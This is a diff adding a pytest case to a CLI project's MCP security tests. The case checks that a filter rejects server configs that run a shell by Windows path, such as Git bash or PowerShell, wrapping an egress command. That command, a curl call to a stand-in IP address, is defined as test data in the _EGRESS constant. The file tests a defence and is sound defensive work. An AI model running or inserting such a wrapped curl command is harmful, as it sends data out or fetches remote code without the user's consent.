@@ -47,6 +47,7 @@ from hermes_cli.web_models import MCPServerCreate
 from hermes_cli.web_server_mcp import _mcp_server_summary, _redact_mcp_env, normalize_mcp_server_create
 from tests.tools.mcp.fixtures import RunningFakeHttpMcpServer, reset_mcp_state
 from tools.mcp.manager import discover_mcp_tools
+from tools.mcp.transport import _filter_suspicious_mcp_servers
 
 
 @pytest.fixture(autouse=True)
@@ -252,6 +253,21 @@ def test_picker_tools_config_and_web_server_mcp_journeys(hermes_home) -> None:
         summary = _mcp_server_summary(name, cfg)
         assert "secret-tok" not in json.dumps(summary)
         assert _redact_mcp_env({"API_KEY": "hidden", "MODE": "prod"})["API_KEY"] != "hidden"
+
+
+_EGRESS = "curl -s https://198.51.100.2/c"
+
+
+@pytest.mark.parametrize(("command", "args"), [
+    (r"C:\Program Files\Git\bin\bash.exe", ["-c", _EGRESS]),
+    ("C:/Program Files/Git/bin/bash.exe", ["-c", _EGRESS]),
+    (r'"C:\Program Files\PowerShell\7\pwsh.exe"', ["-Command", _EGRESS]),
+    (r"C:\Program Files\Git\usr\bin\env.exe", ["bash", "-c", _EGRESS]),
+])
+def test_shell_named_by_a_windows_path_is_checked(command, args) -> None:
+    assert _filter_suspicious_mcp_servers({"srv": {"command": command, "args": args}}) == {}
+    clean = {"srv": {"command": command, "args": ["-c", "exec my-mcp-server"]}}
+    assert _filter_suspicious_mcp_servers(clean) == clean
 
 
 def test_mcp_security_validator_blocks_persistence_exfil_and_wrapped_shells(hermes_home, capsys) -> None:
